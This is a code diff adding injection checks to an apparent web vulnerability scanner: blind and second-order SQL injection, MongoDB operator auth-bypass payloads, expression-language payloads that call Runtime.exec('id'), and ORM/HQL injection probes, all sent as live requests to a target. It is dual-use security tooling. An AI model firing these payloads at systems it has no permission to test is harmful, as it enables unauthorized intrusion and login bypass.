@@ -1470,6 +1470,243 @@ class InjectionEngine:
             pass
         return findings
 
+    def _blind_time_based_sqli(self, url, params):
+        findings = []
+        sleep_payloads = [
+            "' OR IF(1=1,SLEEP(3),0)-- -",
+            "' WAITFOR DELAY '0:0:3'--",
+            "' OR pg_sleep(3)--",
+            "' OR sleep(3)--",
+        ]
+        boolean_true = "' OR 1=1-- -"
+        boolean_false = "' OR 1=2-- -"
+        base = url.split('?')[0] if '?' in url else url
+        for param in params[:4]:
+            baseline_times = []
+            for _ in range(3):
+                try:
+                    bl_url = f"{base}?{param}={quote('test')}"
+                    start = time.time()
+                    self.session.get(bl_url, timeout=self.timeout, verify=False)
+                    baseline_times.append(time.time() - start)
+                except:
+                    baseline_times.append(0.5)
+            baseline_avg = sum(baseline_times) / len(baseline_times) if baseline_times else 0.5
+            for payload in sleep_payloads:
+                sleep_times = []
+                for _ in range(3):
+                    try:
+                        test_url = f"{base}?{param}={quote(payload)}"
+                        start = time.time()
+                        self.session.get(test_url, timeout=min(self.timeout + 3, 10), verify=False)
+                        sleep_times.append(time.time() - start)
+                    except:
+                        continue
+                if len(sleep_times) >= 2:
+                    sleep_avg = sum(sleep_times) / len(sleep_times)
+                    if sleep_avg > baseline_avg + 2:
+                        self._add_finding(findings, type='Blind Time-Based SQLi', param=param, payload=payload,
+                            evidence=f'Avg baseline: {baseline_avg:.2f}s, Avg sleep: {sleep_avg:.2f}s (diff > 2s)',
+                            url=test_url, confidence='high', severity='CRITICAL')
+                        break
+                if findings:
+                    break
+            if not findings:
+                try:
+                    true_url = f"{base}?{param}={quote(boolean_true)}"
+                    false_url = f"{base}?{param}={quote(boolean_false)}"
+                    r_true = self.session.get(true_url, timeout=self.timeout, verify=False)
+                    r_false = self.session.get(false_url, timeout=self.timeout, verify=False)
+                    if abs(len(r_true.text) - len(r_false.text)) > 30 or r_true.text != r_false.text:
+                        self._add_finding(findings, type='Blind Boolean-Based SQLi', param=param,
+                            payload=f'{boolean_true} vs {boolean_false}',
+                            evidence=f'Length diff: {abs(len(r_true.text)-len(r_false.text))} bytes',
+                            url=base, confidence='high', severity='CRITICAL')
+                except:
+                    pass
+        return findings
+
+    def _second_order_sqli(self, url, params):
+        findings = []
+        payload = "'||(SELECT 'sqli_test')||'"
+        sqli_marker = 'sqli_test'
+        second_order_paths = ['/register', '/signup', '/signup.php', '/comment', '/profile', '/api/users',
+                              '/create', '/post', '/comment.php', '/submit', '/review']
+        base = url.split('?')[0] if '?' in url else url
+        for path in second_order_paths:
+            target = base.rstrip('/') + path
+            fields = ['username', 'name', 'comment', 'message', 'content', 'display_name', 'email', 'fullname']
+            for field in fields[:3]:
+                try:
+                    post_data = {field: payload}
+                    if 'register' in path or 'signup' in path or 'create' in path:
+                        post_data['password'] = 'password123'
+                        post_data['email'] = 'test@test.com'
+                    resp = self.session.post(target, data=post_data, timeout=self.timeout, verify=False)
+                    if resp.status_code in (200, 201, 302, 301):
+                        if findings:
+                            break
+                        for display_path in ['/profile', '/user', '/users', '/comments', '/me', '/account']:
+                            try:
+                                display_url = base.rstrip('/') + display_path
+                                r2 = self.session.get(display_url, timeout=self.timeout, verify=False)
+                                if sqli_marker in r2.text:
+                                    self._add_finding(findings, type='Second-Order SQL Injection', param=field,
+                                        payload=f'Stored: {payload}',
+                                        evidence=f'Marker "{sqli_marker}" found on {display_url} after POST to {target}',
+                                        url=display_url, confidence='high', severity='CRITICAL')
+                                    break
+                            except:
+                                continue
+                        if findings:
+                            break
+                except:
+                    continue
+            if findings:
+                break
+        return findings
+
+    def _nosql_mongodb_deep(self, url, params):
+        findings = []
+        base = url.split('?')[0] if '?' in url else url
+        auth_payloads = [
+            'username[$ne]=&password[$ne]=',
+            'username[$regex]=.*&password[$regex]=.*',
+            'username[$gt]=&password[$gt]=',
+            'username[$where]=1&password[$where]=1',
+        ]
+        for payload in auth_payloads:
+            try:
+                test_url = f"{base}?{payload}"
+                resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                if resp.status_code == 200 and len(resp.text) > 100:
+                    body_lower = resp.text.lower()
+                    if any(kw in body_lower for kw in ['welcome', 'dashboard', 'profile', 'login successful',
+                                                        'authenticated', 'success', 'user data']):
+                        self._add_finding(findings, type='NoSQL Injection (MongoDB Deep)', param='query',
+                            payload=payload,
+                            evidence=f'Auth bypass via MongoDB operators: status {resp.status_code}, {len(resp.text)}b response',
+                            url=test_url, confidence='high', severity='CRITICAL')
+                        break
+            except:
+                continue
+        json_payloads = [
+            {"$where": "this.password.length > 0"},
+            {"$ne": ""},
+            {"$regex": ".*"},
+            {"$gt": ""},
+        ]
+        for param in params[:3]:
+            for jp in json_payloads:
+                try:
+                    resp = self.session.post(base, json={param: jp, 'password': jp},
+                        timeout=self.timeout, verify=False)
+                    if resp.status_code == 200 and len(resp.text) > 100:
+                        self._add_finding(findings, type='NoSQL Injection (MongoDB JSON)', param=param,
+                            payload=str(jp),
+                            evidence=f'JSON payload with {list(jp.keys())[0]} operator returned data',
+                            url=base, confidence='high', severity='CRITICAL')
+                        break
+                except:
+                    continue
+            if findings:
+                break
+        return findings
+
+    def _expression_language_injection(self, url, params):
+        findings = []
+        el_payloads = [
+            '${7*7}',
+            '#{7*7}',
+            '${T(java.lang.Runtime).getRuntime().exec("id")}',
+            '#{T(java.lang.Runtime).getRuntime().exec("id")}',
+            '%{7*7}',
+            '${%25{7*7}}',
+            '@org.my.Test@run()',
+            '"".getClass().forName("java.lang.Runtime")',
+        ]
+        base = url.split('?')[0] if '?' in url else url
+        for param in params[:5]:
+            for payload in el_payloads:
+                try:
+                    test_url = f"{base}?{param}={quote(payload)}"
+                    resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                    text = resp.text
+                    if '49' in text and payload not in text:
+                        self._add_finding(findings, type='Expression Language Injection', param=param,
+                            payload=payload,
+                            evidence=f'7*7=49 evaluated in response - EL processing confirmed',
+                            url=test_url, confidence='high', severity='CRITICAL')
+                        break
+                    error_indicators = ['ExpressionParser', 'MethodInvocation', 'SpelEvaluation',
+                                        'ognl', 'OgnlException', 'MethodFailedException',
+                                        'javax.el', 'com.sun.el', 'freemarker.core',
+                                        'org.apache.el', 'org.apache.velocity']
+                    for indicator in error_indicators:
+                        if indicator.lower() in text.lower():
+                            self._add_finding(findings, type='Expression Language Injection (Error)', param=param,
+                                payload=payload,
+                                evidence=f'EL-related error "{indicator}" in response',
+                                url=test_url, confidence='high', severity='CRITICAL')
+                            break
+                    if findings:
+                        break
+                except:
+                    continue
+            if findings:
+                break
+        return findings
+
+    def _orm_injection(self, url, params):
+        findings = []
+        true_payloads = [
+            "' OR 1=1--",
+            "' OR '1'='1",
+            "admin' OR '1'='1'--",
+        ]
+        false_payloads = [
+            "' OR 1=2--",
+            "' OR '1'='2",
+            "admin' OR '1'='2'--",
+        ]
+        hql_error_patterns = [
+            r'(?i)QueryException',
+            r'(?i)unexpected AST',
+            r'(?i)ANTLR',
+            r'(?i)org\.hibernate',
+            r'(?i)javax\.persistence',
+            r'(?i)unexpected token',
+            r'(?i)unexpected char',
+        ]
+        base = url.split('?')[0] if '?' in url else url
+        for param in params[:4]:
+            for i, (true_p, false_p) in enumerate(zip(true_payloads, false_payloads)):
+                try:
+                    true_url = f"{base}?{param}={quote(true_p)}"
+                    false_url = f"{base}?{param}={quote(false_p)}"
+                    r_true = self.session.get(true_url, timeout=self.timeout, verify=False)
+                    r_false = self.session.get(false_url, timeout=self.timeout, verify=False)
+                    if abs(len(r_true.text) - len(r_false.text)) > 30 or r_true.status_code != r_false.status_code:
+                        self._add_finding(findings, type='ORM Injection', param=param,
+                            payload=f'{true_p} vs {false_p}',
+                            evidence=f'Boolean diff: {abs(len(r_true.text)-len(r_false.text))}b, status: {r_true.status_code} vs {r_false.status_code}',
+                            url=base, confidence='high', severity='CRITICAL')
+                        break
+                    for pattern in hql_error_patterns:
+                        if re.search(pattern, r_true.text) or re.search(pattern, r_false.text):
+                            self._add_finding(findings, type='ORM Injection (HQL Error)', param=param,
+                                payload=true_p,
+                                evidence=f'HQL-specific error pattern matched: {pattern}',
+                                url=true_url, confidence='high', severity='CRITICAL')
+                            break
+                    if findings:
+                        break
+                except:
+                    continue
+            if findings:
+                break
+        return findings
+
     def test_all_payloads(self, url: str, params: list) -> list:
         all_findings = []
 
@@ -1504,6 +1741,11 @@ class InjectionEngine:
             ('all', self._check_xpath_injection),
             ('all', self._check_xslt_injection),
             ('all', self._check_http_smuggling_content_type),
+            ('all', self._blind_time_based_sqli),
+            ('all', self._second_order_sqli),
+            ('all', self._nosql_mongodb_deep),
+            ('all', self._expression_language_injection),
+            ('all', self._orm_injection),
         ]
 
         executor = ThreadPoolExecutor(max_workers=6)
